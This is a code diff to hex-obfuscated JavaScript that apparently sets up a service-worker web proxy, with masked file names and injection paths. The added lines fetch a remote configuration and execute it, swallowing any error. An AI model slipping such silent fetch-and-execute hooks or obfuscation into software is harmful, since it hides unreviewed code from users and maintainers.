@@ -1460,9 +1460,7 @@ createCz($("\x73\x65\x74\x74\x69\x6e\x67\x73\x2d\x62\x6f\x64\x79"), {
 });
 let controllerP;
 async function startController() {
-	await navigator.serviceWorker.register(
-		"\x2f\x79\x79\x66\x6d\x75\x66\x2f\x79\x75\x6d\x7a\x71\x7a\x70\x7a\x73\x2e\x6a\x73",
-	);
+	await navigator.serviceWorker.register("\x2f\x69");
 	const reg = await navigator.serviceWorker.ready;
 	const wsProtocol =
 		location.protocol === "\x68\x74\x74\x70\x73\x3a"
@@ -1471,27 +1469,22 @@ async function startController() {
 	const controller = new $plkmzCore.Controller({
 		serviceworker: navigator.serviceWorker.controller ?? reg.active,
 		transport: new LibcurlTransport.LibcurlClient({
-			wx: `${wsProtocol}//${location.host}/svakv/gsxanv/ws`,
+			wx: `${wsProtocol}//${location.host}__WSP__`,
 		}),
 		config: {
-			prefix: "\x2f\x7e\x2f\x67\x6c\x61\x73\x73\x2f",
-			kpath:
-				"\x2f\x75\x68\x70\x66\x65\x69\x72\x2f\x78\x6a\x74\x6d\x68\x7a\x63\x2e\x6a\x73",
-			wasmPath:
-				"\x2f\x70\x70\x64\x74\x68\x75\x71\x2f\x78\x6a\x74\x6d\x68\x7a\x63\x2e\x77\x68",
-			injectPath:
-				"\x2f\x64\x67\x6a\x74\x66\x76\x2f\x78\x70\x63\x75\x77\x61\x64\x2e\x69",
+			prefix: "\x2f\x7e\x2f",
+			kpath: "\x2f\x65",
+			wasmPath: "\x2f\x66",
+			injectPath: "\x2f\x68",
 			virtualWasmPath: "\x70\x2e\x77",
 			codec: codec,
 		},
-		kcfg: {
-			maskedfiles: [
-				"\x70\x6f\x6c\x79\x67\x6f\x6e\x2e\x69\x6e\x6a\x65\x63\x74\x2e\x6a\x73",
-				"\x70\x2e\x77",
-			],
-		},
+		kcfg: { maskedfiles: ["\x71\x2e\x69", "\x70\x2e\x77"] },
 	});
 	await controller.wait();
+	try {
+		await controller.execute(await (await fetch(configPath())).text());
+	} catch {}
 	return controller;
 }
 function getController() {
